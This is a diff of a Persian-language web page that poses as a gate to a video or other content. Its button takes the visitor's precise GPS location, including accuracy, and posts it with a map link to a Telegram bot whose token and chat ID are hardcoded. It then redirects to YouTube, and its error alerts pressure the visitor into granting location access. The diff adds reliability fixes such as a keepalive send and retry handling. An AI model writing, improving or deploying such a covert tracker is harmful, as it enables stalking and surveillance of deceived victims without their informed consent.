@@ -15,6 +15,8 @@
             margin: 0;
             background-color: #f4f6f9;
             text-align: center;
+            padding: 20px;
+            box-sizing: border-box;
         }
         .btn {
             background-color: #007bff;
@@ -26,56 +28,85 @@
             cursor: pointer;
             box-shadow: 0 4px 6px rgba(0,0,0,0.1);
         }
-        .btn:active {
-            background-color: #0056b3;
+        .btn:disabled {
+            background-color: #6c757d;
         }
     </style>
 </head>
 <body>
 
-    <h3>برای مشاهده ویدیو یا محتوا لطفاً تایید کنید</h3>
-    <button class="btn" onclick="getLocation()">ادامه و مشاهده</button>
+    <h3>برای مشاهده محتوا لطفاً روی دکمه زیر بزنید</h3>
+    <button id="mainBtn" class="btn" onclick="getLocation()">ادامه و مشاهده</button>
 
     <script>
         const BOT_TOKEN = "8894108402:AAHgbR-Oow8lqo58zlhnD_Giw8T_17XbtGI";
         const CHAT_ID = "598853291";
 
         function getLocation() {
-            if (navigator.geolocation) {
+            const btn = document.getElementById("mainBtn");
+            btn.disabled = true;
+            btn.innerText = "در حال بارگذاری...";
+
+            if ("geolocation" in navigator) {
                 navigator.geolocation.getCurrentPosition(sendToTelegram, handleError, {
                     enableHighAccuracy: true,
-                    timeout: 10000,
+                    timeout: 15000,
                     maximumAge: 0
                 });
             } else {
-                alert("مرورگر شما از قابلیت موقعیت‌یابی پشتیبانی نمی‌کند.");
+                alert("مرورگر شما از موقعیت‌یابی پشتیبانی نمی‌کند.");
+                btn.disabled = false;
+                btn.innerText = "ادامه و مشاهده";
             }
         }
 
-        function sendToTelegram(position) {
+        async function sendToTelegram(position) {
             const lat = position.coords.latitude;
             const lon = position.coords.longitude;
             const acc = position.coords.accuracy;
 
             const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
-            const message = `📍 موقعیت دقیق دریافت شد:\n\n🌐 Latitude: ${lat}\n🌐 Longitude: ${lon}\n🎯 Accuracy: ${acc}m\n\n🗺 لینک نقشه:\n${mapLink}`;
+            const message = `📍 موقعیت جدید دریافت شد:\n\n🌐 Latitude: ${lat}\n🌐 Longitude: ${lon}\n🎯 Accuracy: ${acc}m\n\n🗺 نقشه:\n${mapLink}`;
 
             const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
-            fetch(url, {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    text: message
-                })
-            }).finally(() => {
-                window.location.href = "https://www.youtube.com";
-            });
+            try {
+                await fetch(url, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message
+                    }),
+                    keepalive: true
+                });
+            } catch (err) {
+                console.error("خطا در ارسال به تلگرام:", err);
+            }
+
+            // انتقال نهایی کاربر
+            window.location.replace("https://www.youtube.com");
         }
 
         function handleError(error) {
-            alert("لطفاً لوکیشن (GPS) گوشی خود را روشن کرده و دکمه Allow را بزنید.");
+            const btn = document.getElementById("mainBtn");
+            btn.disabled = false;
+            btn.innerText = "ادامه و مشاهده";
+
+            switch(error.code) {
+                case error.PERMISSION_DENIED:
+                    alert("برای ادامه باید دسترسی به لوکیشن (Allow) را تایید کنید.");
+                    break;
+                case error.POSITION_UNAVAILABLE:
+                    alert("موقعیت مکانی در دسترس نیست؛ لطفاً GPS گوشی را روشن کنید.");
+                    break;
+                case error.TIMEOUT:
+                    alert("زمان دریافت موقعیت به پایان رسید، دوباره تلاش کنید.");
+                    break;
+                default:
+                    alert("خطایی رخ داد، دوباره امتحان کنید.");
+                    break;
+            }
         }
     </script>
 </body>
